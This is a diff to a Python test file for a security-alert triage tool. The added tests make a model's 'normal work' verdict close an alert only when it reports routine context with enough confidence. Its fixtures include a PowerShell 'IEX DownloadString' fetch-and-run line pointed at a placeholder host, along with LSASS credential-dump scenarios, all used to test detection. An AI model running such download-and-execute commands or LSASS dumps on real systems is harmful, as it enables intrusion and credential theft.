@@ -14,6 +14,8 @@ from alert2attack.domain.events import Event, EventKind
 from alert2attack.domain.scenario import Scenario
 from alert2attack.tools.telemetry import MAX_PAGE, render_event
 
+SURE = {"context": "routine", "confidence": "high"}  # "normal work" closes an alert only when the model says both
+
 
 def _casefile(evidence: str) -> ChatResponse:
     return ChatResponse(
@@ -217,7 +219,7 @@ def test_the_act_is_checked_against_the_events(
     downloader_scenario: Scenario, parent: str, command: str, act: str, verdict: str
 ) -> None:
     event = _start(downloader_scenario, SYS + "rundll32.exe", SYS + parent, command)
-    answer = {"events": [{"id": event.event_id, "text": "It ran."}], "act": act, "summary": "It ran."}
+    answer = {"events": [{"id": event.event_id, "text": "It ran."}], "act": act, "summary": "It ran."} | SURE
     assert expand(answer, [event], event, {})["verdict"] == verdict
 
 
@@ -282,7 +284,7 @@ def test_normal_work_does_not_cover_a_program_that_can_dump_lsass(
     downloader_scenario: Scenario, image: str, expected: str
 ) -> None:
     trigger = _reads(downloader_scenario, image, "lsass.exe", 1)
-    answer = {"events": [{"id": "ev-0001", "text": "It ran."}], "act": "normal_work", "summary": "It ran."}
+    answer = {"events": [{"id": "ev-0001", "text": "It ran."}], "act": "normal_work", "summary": "It ran."} | SURE
     assert expand(answer, [trigger], trigger, {})["verdict"].value == expected
 
 
@@ -348,7 +350,7 @@ def test_software_registering_itself_goes_to_a_person_and_anything_more_is_an_at
 def test_a_script_behind_the_alert_is_seen_without_process_ids(downloader_scenario: Scenario) -> None:
     ps = SYS + "WindowsPowerShell\\v1.0\\powershell.exe"
     event = _start(downloader_scenario, SYS + "reg.exe", ps, "reg add x").model_copy(update={"pid": None, "ppid": None})
-    answer = {"events": [], "act": "normal_work", "summary": "It ran."}
+    answer = {"events": [], "act": "normal_work", "summary": "It ran."} | SURE
     assert expand(answer, [event], event, {})["verdict"] == "suspicious"
 
 
@@ -428,7 +430,7 @@ def test_remote_startup_requires_cited_execution_and_attributes_the_right_write(
             "details": "IEX DownloadString https://example.invalid",
         }
     )
-    answer = {"events": [{"id": trigger.event_id}, {"id": other.event_id}], "act": "normal_work"}
+    answer = {"events": [{"id": trigger.event_id}, {"id": other.event_id}], "act": "normal_work"} | SURE
     result = expand(answer, [trigger, other], trigger, {})
     assert result["verdict"].value == "malicious"
     assert result["scope"]["persistence"][0]["evidence"] == [other.event_id]
@@ -453,7 +455,7 @@ def test_normal_work_does_not_cover_a_start_by_wmi_or_one_that_led_to_a_shell(
     after = trigger.model_copy(
         update={"event_id": "ev-0002", "pid": 9001, "ppid": trigger.pid, "image": child, "parent_image": trigger.image}
     )
-    answer = {"events": [], "act": "normal_work", "summary": "It ran."}
+    answer = {"events": [], "act": "normal_work", "summary": "It ran."} | SURE
     assert expand(answer, [trigger, after], trigger, {})["verdict"].value == expected
 
 
@@ -465,5 +467,38 @@ def test_normal_work_does_not_cover_a_started_program_that_connected_out(
     connection = trigger.model_copy(
         update={"event_id": "ev-0002", "kind": EventKind.NETWORK_CONNECT, "pid": pid, "ppid": None}
     ).model_copy(update={"ts": trigger.ts - timedelta(seconds=4)})  # as Sysmon recorded one real case
-    answer = {"events": [], "act": "normal_work", "summary": "It ran."}
+    answer = {"events": [], "act": "normal_work", "summary": "It ran."} | SURE
     assert expand(answer, [trigger, connection], trigger, {})["verdict"].value == expected
+
+
+@pytest.mark.parametrize(
+    ("said", "expected"),
+    [
+        ({"context": "routine", "confidence": "high"}, "likely_benign"),
+        ({"context": "routine", "confidence": "medium"}, "likely_benign"),
+        ({"context": "routine", "confidence": "low"}, "suspicious"),
+        ({"context": "unconfirmed", "confidence": "high"}, "suspicious"),
+        ({"confidence": "high"}, "suspicious"),  # the provider may not enforce the schema: silence is not a yes
+        ({"context": "routine"}, "suspicious"),
+    ],
+)
+def test_normal_work_closes_an_alert_only_when_the_model_is_sure(
+    downloader_scenario: Scenario, said: dict, expected: str
+) -> None:
+    trigger = _start(downloader_scenario, SYS + "rundll32.exe", SYS + "svchost.exe", "rundll32.exe shell32.dll,Open")
+    answer = {"events": [{"id": trigger.event_id}], "act": "normal_work", "summary": "It ran."} | said
+    out = expand(answer, [trigger], trigger, {})
+    assert out["verdict"].value == expected
+    assert ("ordinary Windows" in out["summary"]) is (expected == "likely_benign")
+
+
+def test_an_unsure_model_does_not_reopen_what_the_records_prove(downloader_scenario: Scenario) -> None:
+    """Windows gives a parent full access to its child, so wininit.exe opening a new LSASS needs no opinion."""
+    trigger = _reads(downloader_scenario, SYS + "wininit.exe", "lsass.exe", 1)
+    boot = _start(downloader_scenario, SYS + "lsass.exe", SYS + "wininit.exe", "lsass.exe")
+    parent = boot.model_copy(update={"event_id": "ev-0009", "pid": 701, "ppid": 60})
+    for act in ("normal_work", "copied_passwords"):
+        answer = {"events": [{"id": "ev-0001"}], "act": act, "context": "unconfirmed", "confidence": "low"}
+        out = expand(answer | {"summary": "It ran."}, [trigger, parent], trigger, {})
+        assert out["verdict"].value == "likely_benign"
+        assert out["confidence"] != "low"  # the records decided, so a later check must not reopen it
